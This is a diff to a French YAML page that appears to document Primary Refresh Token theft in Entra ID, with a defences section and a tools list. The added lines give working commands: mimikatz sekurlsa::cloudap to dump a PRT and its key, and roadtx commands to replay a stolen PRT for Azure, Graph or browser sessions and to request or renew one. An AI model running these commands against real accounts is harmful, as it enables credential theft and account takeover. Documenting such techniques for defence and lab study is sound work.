@@ -26,5 +26,7 @@ sections:
       - "**Parade** : TPM obligatoire, accès conditionnel exigeant la conformité de l'appareil, Credential Guard."
   - titre: Outils
     points:
-      - "mimikatz `sekurlsa::cloudap`"
-      - "`roadtx prt`, `roadtx importprt`, `roadtx gettokens`"
+
+      - "mimikatz `sekurlsa::cloudap` (en SYSTEM) — affiche le PRT, la `KeyValue` (clé dérivée, à déchiffrer avec le `Nonce` de la session) ; `roadtx describe` vérifie un PRT extrait."
+      - "Utiliser le PRT volé : `roadtx prtauth --prt <PRT> --prt-sessionkey <clé_dérivée> -c azcli -r azrm` (ou `-c msgraph -r msgraph --tokens-stdout`) ; `roadtx browserprtauth -url https://office.com` ouvre une session navigateur."
+      - "En demander un neuf : `roadtx prt -u utilisateur@domaine.lab -p motdepasse --key-pem blogdevice.key --cert-pem blogdevice.pem` (appareil enregistré par `roadtx device`), ou renouveler le volé : `roadtx prt -a renew --prt <PRT> --prt-sessionkey <clé>`."
